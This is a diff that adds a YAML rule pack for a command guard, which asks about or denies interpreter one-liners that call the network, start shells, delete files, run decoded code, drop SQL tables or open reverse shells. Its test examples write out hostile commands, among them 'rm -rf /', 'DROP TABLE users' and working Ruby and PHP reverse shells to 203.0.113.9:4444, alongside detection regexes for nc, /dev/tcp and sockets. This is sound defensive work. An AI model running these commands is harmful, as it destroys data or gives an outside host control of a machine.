@@ -1,0 +1,144 @@
+# One-liners of other languages. The code is never parsed, so these rules look
+# for conservative signs only. Paths that the code names are covered by the
+# credential and guard rules.
+version: 1
+pack: interpreter
+lists:
+  network_patterns:
+    - '(?i)\b(tcpsocket|udpsocket|urllib|requests\.(get|post|put|delete|request)|httpx|aiohttp|http\.client|urlopen|xmlhttprequest|axios|got\(|node-fetch|net/http|net::http|open-uri|lwp::|curl_exec|fsockopen|stream_socket_client|socket\.(socket|create_connection)|new socket|net\.connect|net\.createconnection|http\.request|https\.request|http\.get|https\.get|fetch\s*\()'
+    - '(?i)require\s*\(\s*["'']((node:)?(https?|net|dgram|tls|http2))["'']\s*\)'
+    - '(?i)\b(curl|wget|nc|ncat)\s+[-\w:/]'
+  shell_out_patterns:
+    - '(?i)\b(os\.system|os\.popen|subprocess|child_process|popen\s*\(|system\s*\(|execsync\s*\(|execfile\s*\(|shell_exec|passthru|proc_open|io\.popen|backtick|`[^`]+`)'
+  delete_patterns:
+    - '(?i)(shutil\.rmtree|os\.(remove|unlink|rmdir|removedirs)|\bunlink(sync)?\s*\(|fs\.(rm|rmdir|unlink)(sync)?|\b(rmsync|rmdirsync|unlinksync)\b|rimraf|file\.delete|fileutils\.(rm|remove)|remove-item|\brm\s+-[a-z]*[rf]|rmtree)'
+  dynamic_patterns:
+    - '(?i)(\beval\s*\(|\bexec\s*\(|\bcompile\s*\(|__import__|\bgetattr\s*\(|b64decode|base64\.|frombase64|fromcharcode|\batob\s*\(|\bnew function\s*\(|\bfunction\s*\(\s*\)\s*\{|marshal\.loads|pickle\.loads|\bchr\s*\(.*\bchr\s*\()'
+  decoded_exec_patterns:
+    - '(?i)(\b(eval|exec)\s*\(.*(b64decode|frombase64|fromcharcode|\batob\s*\(|base64\.)|(b64decode|frombase64|\batob\s*\().*\b(eval|exec)\s*\()'
+  sql_destructive_patterns:
+    - '(?i)\b(drop|truncate)\s+(table|database|schema|view)\b'
+    - '(?i)\bdelete\s+from\s+\w+\s*(;|["'']|$)'
+  reverse_shell_patterns:
+    - '(?is)(tcpsocket|udpsocket|io::socket|fsockopen|socket\.socket|net\.socket|new socket|/dev/tcp).*(/bin/(ba)?sh|\bsh\s+-i|dup2|cmd\.exe|powershell)'
+    - '(?is)(/bin/(ba)?sh|\bsh\s+-i|dup2).*(tcpsocket|udpsocket|io::socket|fsockopen|socket\.socket|net\.socket|new socket)'
+rules:
+  - id: interpreter.network
+    kind: interpreter
+    patterns: ["@network_patterns"]
+    verdict: ask
+    caps: [net_upload]
+    reason: "The {interpreter} one-liner makes network calls, which the guard cannot inspect."
+    intent: "network access from {interpreter} code"
+    alternative: Use curl with an explicit URL, or put the code in a script file for the user to review.
+    examples:
+      match:
+        - "python3 -c \"import urllib.request; urllib.request.urlopen('https://example.com')\""
+        - "node -e \"fetch('https://example.com')\""
+        - "ruby -e \"require 'net/http'; Net::HTTP.get(URI('https://example.com'))\""
+      not_match:
+        - "python3 -c \"print(1+1)\""
+        - "node -e \"console.log(process.version)\""
+
+  - id: interpreter.decoded-exec
+    kind: interpreter
+    patterns: ["@decoded_exec_patterns"]
+    verdict: deny
+    reason: "The {interpreter} one-liner decodes text and runs it, which hides what executes."
+    intent: "run decoded code in {interpreter}"
+    alternative: Write the code out plainly or put it in a script file for the user to review.
+    message: "The script decodes text and runs it."
+    fix_suggestion: "Write the code to a file in plain text and run that file."
+    examples:
+      match:
+        - "python3 -c \"import base64; exec(base64.b64decode('cHJpbnQoMSk='))\""
+        - "node -e \"eval(atob('MSsx'))\""
+      not_match:
+        - "python3 -c \"import base64; print(base64.b64decode('aGk='))\""
+        - "node -e \"console.log(atob('aGk='))\""
+
+  - id: interpreter.dynamic-code
+    kind: interpreter
+    patterns: ["@dynamic_patterns"]
+    verdict: ask
+    reason: "The {interpreter} one-liner builds or decodes code at run time, so it cannot be read in advance."
+    intent: "dynamic code in {interpreter}"
+    alternative: Write the code out plainly or put it in a script file for the user to review.
+    examples:
+      match:
+        - "python3 -c \"import base64; exec(base64.b64decode('cHJpbnQoMSk='))\""
+        - "node -e \"eval(atob('MSsx'))\""
+      not_match:
+        - "python3 -c \"print(sorted([3,1,2]))\""
+
+  - id: interpreter.shell-out
+    kind: interpreter
+    patterns: ["@shell_out_patterns"]
+    verdict: ask
+    reason: "The {interpreter} one-liner starts other programs, which the guard cannot inspect."
+    intent: "run programs from {interpreter} code"
+    alternative: Run the program directly so it can be checked.
+    examples:
+      match:
+        - "python3 -c \"import os; os.system('rm -rf /')\""
+        - "node -e \"require('child_process').execSync('id')\""
+        - "perl -e 'system(\"id\")'"
+        - "awk 'BEGIN{system(\"ls\")}'"
+      not_match:
+        - "python3 -c \"print('system info')\""
+        - "awk '{print $1}' file.txt"
+
+  - id: interpreter.delete
+    kind: interpreter
+    patterns: ["@delete_patterns"]
+    verdict: ask
+    reason: "The {interpreter} one-liner deletes files, which the guard cannot inspect."
+    intent: "delete files from {interpreter} code"
+    alternative: Delete with rm on exact paths so the paths can be checked.
+    examples:
+      match:
+        - "python3 -c \"import shutil; shutil.rmtree('build')\""
+        - "node -e \"require('fs').rmSync('dist', {recursive: true})\""
+      not_match:
+        - "python3 -c \"print('remove nothing')\""
+
+  - id: interpreter.large-code
+    kind: interpreter
+    check: large
+    verdict: ask
+    reason: "The {interpreter} one-liner is too long to review at a glance."
+    intent: "long inline {interpreter} code"
+    alternative: Put the code in a script file so it can be reviewed.
+    examples:
+      match:
+        - "python3 -c \"print('<<700*a>>')\""
+      not_match:
+        - "python3 -c \"print(1)\""
+
+  - id: interpreter.sql-destructive
+    kind: interpreter
+    patterns: ["@sql_destructive_patterns"]
+    verdict: ask
+    reason: "The {interpreter} one-liner runs a statement that drops or empties data."
+    intent: "destructive SQL from {interpreter} code"
+    alternative: Run the statement in a transaction on a copy, or ask the user to run it.
+    examples:
+      match:
+        - "python3 -c \"import psycopg2;c=psycopg2.connect('host=prod');c.cursor().execute('DROP TABLE users')\""
+      not_match:
+        - "python3 -c \"print('select 1')\""
+
+  - id: interpreter.reverse-shell
+    kind: interpreter
+    patterns: ["@reverse_shell_patterns"]
+    verdict: deny
+    reason: "The {interpreter} one-liner opens a socket and hands it to a shell, which is a reverse shell."
+    intent: "reverse shell from {interpreter} code"
+    alternative: Nothing safe matches this goal.
+    examples:
+      match:
+        - "ruby -rsocket -e 'f=TCPSocket.open(\"203.0.113.9\",4444).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'"
+        - "php -r '$s=fsockopen(\"203.0.113.9\",4444);exec(\"/bin/sh -i <&3 >&3 2>&3\");'"
+      not_match:
+        - "ruby -e 'puts 1'"
+        - "python3 -c \"print('shell')\""
